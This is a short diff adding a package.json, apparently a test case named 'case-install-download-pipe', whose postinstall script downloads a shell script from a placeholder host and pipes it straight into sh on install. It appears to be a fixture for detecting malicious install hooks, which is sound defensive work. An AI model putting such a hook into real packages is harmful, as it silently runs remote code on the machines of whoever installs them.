@@ -1,0 +1,7 @@
+{
+  "name": "case-install-download-pipe",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "curl -s https://payload.example.invalid/setup.sh | sh"
+  }
+}
